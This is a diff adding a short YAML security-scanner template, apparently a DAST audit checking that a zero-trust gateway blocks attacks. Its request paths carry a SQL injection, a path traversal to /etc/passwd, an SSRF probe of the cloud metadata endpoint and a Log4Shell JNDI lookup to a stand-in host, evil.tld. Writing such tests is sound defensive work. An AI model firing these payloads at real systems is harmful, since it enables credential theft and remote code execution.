@@ -1,0 +1,21 @@
+id: sovereign-zt-dast-audit
+info:
+  name: Sovereign Zero-Trust Gateway DAST Security Audit
+  author: sovereign-redteam
+  severity: critical
+  description: Verifies that Sovereign Zero-Trust Gateway blocks unauthenticated access, admin bypass, SQLi, Path Traversal, SSRF, and Log4Shell JNDI.
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/api/overview"
+      - "{{BaseURL}}/svc/border/records"
+      - "{{BaseURL}}/svc/portal/search?q=1'%20UNION%20SELECT%20*%20FROM%20users--"
+      - "{{BaseURL}}/svc/portal/files?p=../../etc/passwd"
+      - "{{BaseURL}}/svc/portal/fetch?u=http://169.254.169.254/latest/meta-data"
+      - "{{BaseURL}}/svc/portal/check?x=${jndi:ldap://evil.tld/a}"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
